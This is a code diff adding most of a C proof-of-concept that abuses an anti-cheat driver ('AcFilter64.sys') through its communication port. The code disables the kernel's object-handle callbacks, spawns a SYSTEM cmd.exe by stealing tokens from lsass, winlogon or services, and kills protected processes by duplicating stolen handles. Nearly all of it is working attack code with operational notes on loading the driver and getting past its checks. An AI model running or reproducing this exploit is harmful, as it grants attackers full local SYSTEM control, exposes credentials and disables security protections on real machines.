+            printf("  [-] cmd 11 class 0x40 failed: hr=0x%08lX\n",
+                   (unsigned long)hr);
+            free(info);
+            return NULL;
+        }
+    }
+    printf("  [*] handle table%s: %llu entries (returnLength=%lu, buffer=%lu)\n",
+           via_driver ? " (via cmd 11)" : "",
+           (unsigned long long)info->count, (unsigned long)ret,
+           (unsigned long)len);
+
+    if (info->count == 0 || 16 + info->count * sizeof(SYS_HANDLE_ENTRY) > len) {
+        printf("  [-] handle table truncated\n");
+        free(info);
+        return NULL;
+    }
+    return info;
+}
+
+/* ------------------------------------------------------ wipe_connected()
+ *
+ * Neutralise the registered ob handle filters through the live session.
+ *
+ * This must happen on the same session as any handle open that follows: the
+ * connect handshake applies the feature set, which re-registers the filters.
+ * Keeping the port open also keeps the driver's inactivity watchdog quiet --
+ * with an active session it never restores DriverUnload or queues the
+ * self-unload work item.
+ *
+ * Opens a cmd 0 handle on our own PID for the kernel read/write and closes
+ * only that handle; the session itself stays alive. */
+
+static int wipe_connected(struct driver_session *sess, const char *module_substr,
+                          int list_only)
+{
+    uint64_t base;
+    uint32_t size = 0;
+    char     path[256];
+    HANDLE   hio;
+
+    base = kernel_module_base(module_substr, &size, path, sizeof(path));
+    if (!base) {
+        printf("  [-] no loaded kernel module matching \"%s\"\n"
+               "      (use --module; the default follows the staged image name)\n",
+               module_substr);
+        return 1;
+    }
+    printf("  [*] module   : %s  (base 0x%llX, size 0x%lX)\n", path,
+           (unsigned long long)base, (unsigned long)size);
+
+    hio = ac_open_process(sess, GetCurrentProcessId(),
+                          PROCESS_QUERY_LIMITED_INFORMATION, 0);
+    if (!hio) {
+        printf("  [-] cmd 0 on our own PID failed\n");
+        return 1;
+    }
+    printf("  [*] io handle %p granted 0x%08lX\n", hio,
+           (unsigned long)handle_granted_access(hio));
+
+    if (!wipe_ob_callbacks(sess, base, size, hio, list_only)) {
+        printf("  [-] no ob handle filter could be neutralised\n");
+        CloseHandle(hio);
+        return 1;
+    }
+    CloseHandle(hio);
+    return 0;
+}
+
+/* ---------------------------------------------------- elevate_in_session()
+ *
+ * Start cmd.exe with the target's SYSTEM token through the live session.
+ *
+ *   1. cmd 0   open <pid|name> with PROCESS_QUERY_INFORMATION -- the open
+ *              bypasses SeAccessCheck and PPL.
+ *   2. cmd 2   open its primary token with TOKEN_ALL_ACCESS.
+ *   3. DuplicateTokenEx into a private primary copy, so step 4 does not change
+ *              the target process's own token.
+ *   4. cmd 23  TokenSessionId on the copy.  ZwSetInformationToken runs from a
+ *              work item, PreviousMode = KernelMode, so the SeTcbPrivilege
+ *              check in SepSetTokenInformation is never consulted.  A SYSTEM
+ *              token normally belongs to session 0; CreateProcess* refuses to
+ *              put a process into this interactive session with one.
+ *   5. CreateProcessWithTokenW -> cmd.exe as SYSTEM.
+ *
+ * cmd 23 cannot turn our own token into SYSTEM (TokenPrivileges can only
+ * toggle privileges the token already holds).  The SYSTEM identity comes from
+ * the cmd 2 token; cmd 23 only makes that token usable in this session.
+ *
+ * Typical targets: winlogon.exe, services.exe, lsass.exe. */
+
+static int elevate_in_session(struct driver_session *sess, const char *target)
+{
+    HANDLE      hproc = NULL, htok = NULL, hdup = NULL;
+    STARTUPINFOW        si;
+    PROCESS_INFORMATION pi;
+    wchar_t     sysdir[MAX_PATH];
+    wchar_t     cmdline[2 * MAX_PATH];
+    DWORD       pid;
+    DWORD       sid = 0;
+    uint32_t    target_sid;
+    HRESULT     hr;
+    int         rc = 1;
+
+    pid = resolve_target_pid(target);
+    if (!pid) {
+        printf("  [-] cannot resolve \"%s\"\n", target);
+        return 1;
+    }
+
+    hproc = ac_open_process(sess, pid, PROCESS_QUERY_INFORMATION, 0);
+    if (!hproc) {
+        printf("  [-] cmd 0 did not return a process handle\n");
+        goto out;
+    }
+    printf("  [+] cmd 0 -> process handle %p (PID %lu)\n", hproc,
+           (unsigned long)pid);
+
+    htok = ac_open_process_token(sess, hproc, TOKEN_ALL_ACCESS, 0);
+    if (!htok) {
+        printf("  [-] cmd 2 did not return a token handle\n");
+        goto out;
+    }
+    printf("  [+] cmd 2 -> token handle %p\n", htok);
+
+    if (!DuplicateTokenEx(htok, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation,
+                          TokenPrimary, &hdup)) {
+        printf("  [-] DuplicateTokenEx failed: %lu\n",
+               (unsigned long)GetLastError());
+        goto out;
+    }
+
+    if (ProcessIdToSessionId(GetCurrentProcessId(), &sid))
+        target_sid = sid;
+    else
+        target_sid = 1;
+    printf("  [*] cmd 23 TokenSessionId -> %lu\n", (unsigned long)target_sid);
+    hr = ac_set_token_info(sess, hdup, TokenSessionId, &target_sid,
+                           (uint32_t)sizeof(target_sid), 0);
+    if (FAILED(hr))
+        printf("  [!] cmd 23 result 0x%08lX (no status slot); "
+               "CreateProcessWithTokenW below is the real test\n",
+               (unsigned long)hr);
+    {
+        DWORD got_sid = 0, got_len = 0;
+
+        if (GetTokenInformation(hdup, TokenSessionId, &got_sid,
+                                sizeof(got_sid), &got_len))
+            printf("  [+] token session is now %lu\n", (unsigned long)got_sid);
+        else
+            printf("  [!] cannot read back TokenSessionId: %lu\n",
+                   (unsigned long)GetLastError());
+    }
+
+    if (!enable_privilege("SeImpersonatePrivilege"))
+        printf("  [!] SeImpersonatePrivilege unavailable -- "
+               "CreateProcessWithTokenW needs it\n");
+
+    if (!GetSystemDirectoryW(sysdir, MAX_PATH))
+        lstrcpyW(sysdir, L"C:\\Windows\\System32");
+    lstrcpyW(cmdline, sysdir);
+    lstrcatW(cmdline, L"\\cmd.exe");
+
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    memset(&pi, 0, sizeof(pi));
+
+    printf("  [*] CreateProcessWithTokenW: %ls\n", cmdline);
+    if (!CreateProcessWithTokenW(hdup, LOGON_WITH_PROFILE, NULL, cmdline,
+                                 CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi)) {
+        DWORD e = GetLastError();
+
+        printf("  [-] CreateProcessWithTokenW failed: %lu\n",
+               (unsigned long)e);
+        if (e == ERROR_PRIVILEGE_NOT_HELD)
+            printf("      this process's token cannot impersonate -- run it "
+                   "elevated (SeImpersonatePrivilege)\n");
+        goto out;
+    }
+
+    printf("  [+] SYSTEM cmd.exe started: PID %lu, TID %lu\n",
+           (unsigned long)pi.dwProcessId, (unsigned long)pi.dwThreadId);
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    rc = 0;
+
+out:
+    if (hdup)
+        CloseHandle(hdup);
+    if (htok)
+        CloseHandle(htok);
+    if (hproc)
+        CloseHandle(hproc);
+    return rc;
+}
+
+/* ---------------------------------------------------------- subcommand: kill */
+
+/* Can we get a handle to pid carrying PROCESS_TERMINATE through the port?
+ * Prints what came back either way: on this driver a failed open and a
+ * zero-access handle are both meaningful results.  Only a handle that really
+ * carries PROCESS_TERMINATE is returned; a stripped one is closed again, so the
+ * caller falls through to the next route instead of terminating with a handle
+ * that has no rights (which fails with ERROR_ACCESS_DENIED). */
+static HANDLE open_for_terminate(const struct driver_session *sess, DWORD pid,
+                                 const char *label)
+{
+    HANDLE h = ac_open_process((struct driver_session *)sess, pid,
+                               PROCESS_TERMINATE, 0);
+    ULONG  ga;
+
+    if (!h) {
+        printf("  [*] %s: no handle (every requested bit was removed)\n", label);
+        return NULL;
+    }
+    ga = handle_granted_access(h);
+    printf("  [*] %s: handle %p granted 0x%08lX%s\n", label, h,
+           (unsigned long)ga,
+           (ga & PROCESS_TERMINATE) ? "   <- PROCESS_TERMINATE present" : "");
+    if (!(ga & PROCESS_TERMINATE)) {
+        CloseHandle(h);
+        return NULL;
+    }
+    return h;
+}
+
+/* Duplicate an existing PROCESS_TERMINATE handle to the target out of another
+ * process's handle table.  ObDuplicateObject does not run the access check that
+ * ObOpenObjectByPointer does, which is exactly why the filter registers
+ * OB_OPERATION_HANDLE_DUPLICATE -- and why it is worth retrying once the
+ * callback no longer rewrites the mask. */
+static HANDLE steal_terminate(const struct driver_session *sess, HANDLE href)
+{
+    SYS_HANDLE_INFO *info;
+    uint64_t obj = 0;
+    DWORD    self = GetCurrentProcessId();
+    HANDLE   htgt = NULL, hkill = NULL;
+    size_t   i;
+    int      tried = 0;
+
+    if (!href) {
+        printf("  [-] no handle referencing the target to seed the lookup\n");
+        return NULL;
+    }
+    info = dump_handles(sess);
+    if (!info)
+        return NULL;
+
+    for (i = 0; i < info->count; i++) {
+        if (info->entries[i].pid == self &&
+            info->entries[i].handle == (uint64_t)(uintptr_t)href) {
+            obj = info->entries[i].object;
+            break;
+        }
+    }
+    if (!obj) {
+        printf("  [-] our own handle 0x%llX is not in the table\n",
+               (unsigned long long)(uint64_t)(uintptr_t)href);
+        free(info);
+        return NULL;
+    }
+    printf("  [*] target _EPROCESS = 0x%llX\n", (unsigned long long)obj);
+
+    htgt = ac_open_process((struct driver_session *)sess, self,
+                           PROCESS_DUP_HANDLE, 0);
+    if (!htgt) {
+        printf("  [-] cmd 0 on our own PID failed\n");
+        free(info);
+        return NULL;
+    }
+
+    /* Every entry that references the same _EPROCESS and carries
+     * PROCESS_TERMINATE is a candidate donor; try them in table order (up to a
+     * dozen) and stop at the first duplicate that comes back unstripped. */
+    for (i = 0; i < info->count && tried < 12 && !hkill; i++) {
+        uint64_t donor_handle = info->entries[i].handle;
+        DWORD    donor_pid;
+        HANDLE   hsrc, hdup;
+        ULONG    ga;
+
+        if (info->entries[i].object != obj)
+            continue;
+        if (!(info->entries[i].granted & PROCESS_TERMINATE))
+            continue;
+        if (info->entries[i].pid == self)
+            continue;
+        donor_pid = (DWORD)info->entries[i].pid;
+        tried++;
+
+        printf("  [*] donor: owner PID %lu handle 0x%llX granted 0x%08lX\n",
+               (unsigned long)donor_pid, (unsigned long long)donor_handle,
+               (unsigned long)info->entries[i].granted);
+
+        hsrc = ac_open_process((struct driver_session *)sess, donor_pid,
+                               PROCESS_QUERY_LIMITED_INFORMATION, 0);
+        if (!hsrc) {
+            printf("      [-] cannot open the owner\n");
+            continue;
+        }
+        hdup = ac_dup_handle((struct driver_session *)sess, hsrc, donor_handle,
+                             PROCESS_TERMINATE, htgt, 0);
+        CloseHandle(hsrc);
+        if (!hdup) {
+            printf("      [-] duplicate refused\n");
+            continue;
+        }
+        ga = handle_granted_access(hdup);
+        printf("      [+] duplicated -> %p granted 0x%08lX%s\n", hdup,
+               (unsigned long)ga,
+               (ga & PROCESS_TERMINATE) ? "" : "   <- stripped too");
+        if (ga & PROCESS_TERMINATE)
+            hkill = hdup;
+        else
+            CloseHandle(hdup);
+    }
+
+    CloseHandle(htgt);
+    free(info);
+    if (!hkill)
+        printf("  [-] no donor produced a usable PROCESS_TERMINATE handle\n");
+    return hkill;
+}
+
+/* Resolve "<pid>" or an image name to a PID (0 = not found). */
+static DWORD resolve_target_pid(const char *target)
+{
+    char *end = NULL;
+    DWORD pid = 0;
+
+    if (target[0] != '\0') {
+        unsigned long v = strtoul(target, &end, 10);
+
+        if (end != target && end && *end == '\0' && v <= 0xFFFFFFFFul)
+            pid = (DWORD)v;
+    }
+    if (!pid) {
+        pid = find_pid_by_name(target);
+        if (!pid)
+            return 0;
+    }
+    printf("  [*] \"%s\" -> PID %lu\n", target, (unsigned long)pid);
+    return pid;
+}
+
+/* Terminate pid.  cmd 0 open with PROCESS_TERMINATE first; if that comes back
+ * without the bit (a PPL target's access check runs after the pre-op), duplicate
+ * a donor PROCESS_TERMINATE handle out of another process's table instead --
+ * ObDuplicateObject does not run that access check. */
+static int terminate_target(struct driver_session *sess, DWORD pid)
+{
+    HANDLE h = open_for_terminate(sess, pid, "open PROCESS_TERMINATE");
+
+    if (!h) {
+        HANDLE href;
+
+        printf("\n-- steal a PROCESS_TERMINATE handle\n");
+        href = ac_open_process(sess, pid, PROCESS_QUERY_LIMITED_INFORMATION, 0);
+        if (!href) {
+            printf("  [-] cannot open the target even for the lookup\n");
+            return 1;
+        }
+        h = steal_terminate(sess, href);
+        CloseHandle(href);
+        if (!h) {
+            printf("  [-] no route produced PROCESS_TERMINATE\n");
+            return 1;
+        }
+    }
+
+    if (!TerminateProcess(h, 0)) {
+        printf("  [-] TerminateProcess failed: %lu\n",
+               (unsigned long)GetLastError());
+        CloseHandle(h);
+        return 1;
+    }
+    printf("  [+] TerminateProcess(PID %lu) OK\n", (unsigned long)pid);
+    CloseHandle(h);
+    return 0;
+}
+
+/* ---------------------------------------------------------- subcommand: kill */
+
+static int kill_target_in_session(struct driver_session *sess, const char *target)
+{
+    DWORD pid;
+
+    pid = resolve_target_pid(target);
+    if (!pid) {
+        printf("  [-] no process with image name \"%s\"\n", target);
+        return 1;
+    }
+    return terminate_target(sess, pid);
+}
+
+static void usage(const char *argv0)
+{
+    printf(
+"AcFilter64.sys communication-port PoC\n"
+"\n"
+"usage: %s --sys <file.sys> [options]\n"
+"\n"
+"Starts the driver, opens one port session and keeps it for the whole\n"
+"process: the driver's inactivity watchdog unloads it after ~30 s with no\n"
+"active session.  Commands are then read from stdin:\n"
+"\n"
+"  elevate <pid|name>   SYSTEM cmd.exe with that process's token\n"
+"  wipe [--list]        neutralise the registered ob handle filters\n"
+"  kill <pid|name>      open with PROCESS_TERMINATE and terminate\n"
+"  help                 this text\n"
+"  exit | quit          close the session and unload the driver\n"
+"\n"
+"options:\n"
+"  --sys <file.sys>     image to load (required)\n"
+"  --service NAME       service and port name (default: 16 hex digits)\n"
+"  --altitude STR       minifilter altitude (default: " ALTITUDE_MAGIC "\n"
+"                       plus a random 4-digit number)\n"
+"  --dest PATH          stage here instead of System32\\drivers\n"
+"  --no-copy            ImagePath = --sys; the driver deletes that file\n"
+"  --module SUBSTR      module holding the ob callbacks\n"
+"                       (default: the staged image name)\n"
+"  --key STR            connect key (default \"%s\")\n"
+"  --tag N              connect tag (default 1)\n"
+"  --time local|utc|both  timestamp mode (default both)\n"
+"  --skew-ms N          timestamp skew into the past (default %d)\n"
+"  --header             emit the bitsery config header\n"
+"  --quiet              less connect diagnostics\n"
+"\n"
+"wipe:\n"
+"  Every item in PsProcessType/PsThreadType -> _OBJECT_TYPE.CallbackList\n"
+"  whose Operations is HANDLE_CREATE and/or HANDLE_DUPLICATE gets its\n"
+"  PreOperation and PostOperation repointed at a `xor eax,eax; ret` already\n"
+"  present in AcFilter64's .text (RVA 0xB1AC0).  The list stays intact and\n"
+"  no code page is written.  --list reports and writes nothing.\n"
+"\n"
+"elevate:\n"
+"  cmd 0 opens the target (winlogon.exe, services.exe, lsass.exe), cmd 2\n"
+"  opens its primary token with TOKEN_ALL_ACCESS, DuplicateTokenEx makes a\n"
+"  private copy, cmd 23 sets TokenSessionId on the copy (ZwSetInformationToken\n"
+"  from a work item: PreviousMode = KernelMode, so SeTcbPrivilege is never\n"
+"  checked), then CreateProcessWithTokenW starts cmd.exe.\n"
+"  Needs SeImpersonatePrivilege here (elevated administrator).\n"
+"\n"
+"kill:\n"
+"  Open the target with PROCESS_TERMINATE through cmd 0 and terminate it.\n"
+"  No ob filters are touched, so this only works once `wipe` has removed\n"
+"  the strip.  On a PPL target the kernel's own protection reduction runs\n"
+"  after the pre-op, so the direct open can still come back empty; the\n"
+"  fallback duplicates an existing PROCESS_TERMINATE handle out of another\n"
+"  process's handle table with cmd 9 (ObDuplicateObject, PreviousMode =\n"
+"  KernelMode), which does not run that access check.\n"
+"\n"
+"the driver SELF-DELETES its own image file.  sub_14006B3B0 calls\n"
+"Ac_DeleteFileByName on its registry ImagePath on every exit path, success\n"
+"included -- a force-delete that defeats the loaded-image lock.  Startup\n"
+"stages a throwaway copy into System32\\drivers and leaves the file you\n"
+"passed to --sys alone.  --no-copy / --dest pointing at your original will\n"
+"destroy it, so re-stage from --sys after an unload.\n"
+"\n"
+"load-time config the driver insists on (sub_14006B3B0, on the DriverEntry\n"
+"path).  Startup sets all of it; these are the constraints, for reference:\n"
+"  * ImagePath's parent directory must be named \"drivers\" -> else 0xC000008B\n"
+"  * Group must be exactly \"FSFilter <ServiceName>\"\n"
+"  * Instances\\<ServiceName> Instance must exist, with:\n"
+"      Altitude REG_SZ containing \"" ALTITUDE_MAGIC "\" followed by a non-zero number\n"
+"      Version  REG_QWORD = XXH64(TimeDateStamp|CheckSum|SizeOfCode|SizeOfImage)\n"
+"               XOR that number.  Computed from the .sys, so it tracks rebuilds.\n"
+"\n"
+"notes:\n"
+"  * --time both sends a local FILETIME first (the driver compares against\n"
+"    ExSystemTimeToLocalTime of KUSER_SHARED_DATA.SystemTime) and retries with\n"
+"    UTC on 0xC00000B5.\n"
+"  * --skew-ms biases the timestamp into the past; the driver's window check is\n"
+"    unsigned, so a future timestamp fails outright.\n"
+"  * --header emits the optional bitsery config header (magic bit0 set plus the\n"
+"    0x00FF0C80040402FD type hash).  Off by default -- the short form is\n"
+"    accepted and is one byte-sequence less to get wrong.\n"
+"  * Command traffic (opcode 0 / magic 0x472BD5FC) is RC4-encrypted with the\n"
+"    session key printed at connect time.\n",
+    argv0, DEFAULT_KEY, DEFAULT_SKEW_MS);
+}
+
+static int streq(const char *a, const char *b) { return strcmp(a, b) == 0; }
+
+/* Sixteen hex digits.  Used as the default service name, which is also the
+ * port name and the staged image name (<service>.sys). */
+static void random_hex(char *out, size_t cap)
+{
+    static const char hex[] = "0123456789abcdef";
+    size_t i;
+
+    if (!cap)
+        return;
+    for (i = 0; i + 1 < cap; i++)
+        out[i] = hex[rand() & 15];
+    out[i] = '\0';
+}
+
+/* "389990.83" + a random 4-digit number: the driver's config check wants the
+ * magic substring followed by a non-zero number, and Version = hash ^ number. */
+static void random_altitude(char *out, size_t cap)
+{
+    snprintf(out, cap, "%s%04d", ALTITUDE_MAGIC, 1000 + rand() % 9000);
+}
+
+/* ------------------------------------------------------------- CLI state
+ *
+ * driver_shutdown() is shared by `exit`/`quit` and the console control
+ * handler.  While the session is connected the driver has nulled
+ * DriverObject->DriverUnload (watchdog), so a FilterUnload right after the
+ * close can be refused; the inactivity watchdog then restores it after ~30 s
+ * and unloads (deleting its own service key and image).  Either way the
+ * session is gone and the driver does not stay loaded behind our back. */
+
+static HANDLE      g_port = INVALID_HANDLE_VALUE;
+static const char *g_service = NULL;
+static volatile LONG g_closing = 0;
+
+static void driver_shutdown(void)
+{
+    if (InterlockedExchange(&g_closing, 1) != 0)
+        return;
+
+    if (g_port != INVALID_HANDLE_VALUE && g_port != NULL) {
+        CloseHandle(g_port);
+        g_port = INVALID_HANDLE_VALUE;
+    }
+    if (g_service)
+        cmd_unload(g_service);
+}
+
+static BOOL WINAPI on_ctrl(DWORD type)
+{
+    switch (type) {
+    case CTRL_C_EVENT:
+    case CTRL_BREAK_EVENT:
+    case CTRL_CLOSE_EVENT:
+    case CTRL_LOGOFF_EVENT:
+    case CTRL_SHUTDOWN_EVENT:
+        driver_shutdown();
+        ExitProcess(0);
+    default:
+        return FALSE;
+    }
+}
+
+static void cli_help(void)
+{
+    printf("  elevate <pid|name>   SYSTEM cmd.exe with that process's token\n"
+           "  wipe [--list]        neutralise the registered ob handle filters\n"
+           "  kill <pid|name>      open with PROCESS_TERMINATE and terminate\n"
+           "  help                 this text\n"
+           "  exit | quit          close the session and unload the driver\n");
+}
+
+static int cli_repl(struct driver_session *sess, const char *module_substr)
+{
+    char line[512];
+
+    for (;;) {
+        char *cmd, *arg;
+
+        fputs("acfilter> ", stdout);
+        fflush(stdout);
+        if (!fgets(line, sizeof(line), stdin))
+            break;
+
+        line[strcspn(line, "\r\n")] = '\0';
+        cmd = strtok(line, " \t");
+        if (!cmd)
+            continue;
+        arg = strtok(NULL, " \t");
+
+        if (streq(cmd, "exit") || streq(cmd, "quit"))
+            break;
+
+        if (streq(cmd, "help") || streq(cmd, "?")) {
+            cli_help();
+        } else if (streq(cmd, "wipe")) {
+            int list = 0;
+
+            if (arg) {
+                if (!streq(arg, "--list")) {
+                    printf("  usage: wipe [--list]\n");
+                    continue;
+                }
+                list = 1;
+            }
+            printf("[*] wipe%s\n", list ? " (list only)" : "");
+            wipe_connected(sess, module_substr, list);
+        } else if (streq(cmd, "elevate")) {
+            if (!arg) {
+                printf("  usage: elevate <pid|name>\n");
+                continue;
+            }
+            printf("[*] elevate\n");
+            elevate_in_session(sess, arg);
+        } else if (streq(cmd, "kill")) {
+            if (!arg) {
+                printf("  usage: kill <pid|name>\n");
+                continue;
+            }
+            printf("[*] kill\n");
+            kill_target_in_session(sess, arg);
+        } else {
+            printf("  [-] unknown command: %s (try help)\n", cmd);
+        }
+    }
+    return 0;
+}
+
+int main(int argc, char **argv)
+{
+    const char *service = NULL;
+    const char *module_substr = NULL;
+    char        service_buf[17];
+    char        altitude_buf[24];
+    char        module_buf[260];
+    int         service_given = 0;
+    int         altitude_given = 0;
+    struct connect_opts co;
+    struct load_opts lo;
+    struct driver_session sess;
+    int i;
+
+    memset(&lo, 0, sizeof(lo));
+
+    memset(&co, 0, sizeof(co));
+    co.key        = DEFAULT_KEY;
+    co.tag        = 1;
+    co.skew_ms    = DEFAULT_SKEW_MS;
+    co.time_local = -1;     /* both */
+
+    if (argc < 2) {
+        usage(argv[0]);
+        return 2;
+    }
+    if (streq(argv[1], "-h") || streq(argv[1], "--help")) {
+        usage(argv[0]);
+        return 0;
+    }
+
+    for (i = 1; i < argc; i++) {
+        const char *a = argv[i];
+        const char *v = (i + 1 < argc) ? argv[i + 1] : NULL;
+
+        if (streq(a, "--service") && v)       { service = v; service_given = 1; i++; }
+        else if (streq(a, "--module") && v)   { module_substr = v; i++; }
+        else if (streq(a, "--sys") && v)      { lo.sys_path = v; i++; }
+        else if (streq(a, "--altitude") && v) { lo.altitude = v; altitude_given = 1; i++; }
+        else if (streq(a, "--dest") && v)     { lo.dest = v; i++; }
+        else if (streq(a, "--no-copy"))       { lo.no_copy = 1; }
+        else if (streq(a, "--port") && v)     { co.port = v; i++; }
+        else if (streq(a, "--key") && v)      { co.key = v; i++; }
+        else if (streq(a, "--tag") && v)      { co.tag = (uint32_t)strtoul(v, NULL, 0); i++; }
+        else if (streq(a, "--skew-ms") && v)  { co.skew_ms = (unsigned)strtoul(v, NULL, 0); i++; }
+        else if (streq(a, "--time") && v) {
+            if (streq(v, "local"))     co.time_local = 1;
+            else if (streq(v, "utc"))  co.time_local = 0;
+            else if (streq(v, "both")) co.time_local = -1;
+            else { fprintf(stderr, "--time must be local|utc|both\n"); return 2; }
+            i++;
+        }
+        else if (streq(a, "--header")) co.with_header = 1;
+        else if (streq(a, "--quiet"))  co.quiet_ctx = 1;
+        else { fprintf(stderr, "unknown or incomplete option: %s\n", a); return 2; }
+    }
+    srand((unsigned)(GetTickCount() ^ (GetCurrentProcessId() * 2654435761u)));
+
+    if (!service_given) {
+        random_hex(service_buf, sizeof(service_buf));
+        service = service_buf;
+    }
+    if (!altitude_given) {
+        random_altitude(altitude_buf, sizeof(altitude_buf));
+        lo.altitude = altitude_buf;
+    }
+
+    co.service = service;
+    lo.service = service;
+
+    if (!lo.sys_path) {
+        fprintf(stderr, "--sys <file.sys> is required\n");
+        usage(argv[0]);
+        return 2;
+    }
+
+    if (cmd_load(&lo, module_buf, sizeof(module_buf))) {
+        printf("  [!] load failed; deleting the service entry again\n");
+        delete_service(service);
+        return 1;
+    }
+    if (!module_substr)
+        module_substr = module_buf;
+
+    /* From here on Ctrl+C must unload, even if the connect below is what the
+     * user interrupted. */
+    g_service = service;
+    SetConsoleCtrlHandler(on_ctrl, TRUE);
+
+    if (!do_connect(&co, &sess)) {
+        printf("  [!] connect failed -- unloading the driver again\n");
+        cmd_unload(service);
+        return 1;
+    }
+
+    g_port = sess.port;
+
+    printf("\n[*] session open.  The driver stays loaded for as long as this\n"
+           "    process keeps the port open; Ctrl+C or `exit` unloads it.\n"
+           "    type `help` for the commands.\n\n");
+
+    cli_repl(&sess, module_substr);
+
+    driver_shutdown();
+    return 0;
+}
+
+```
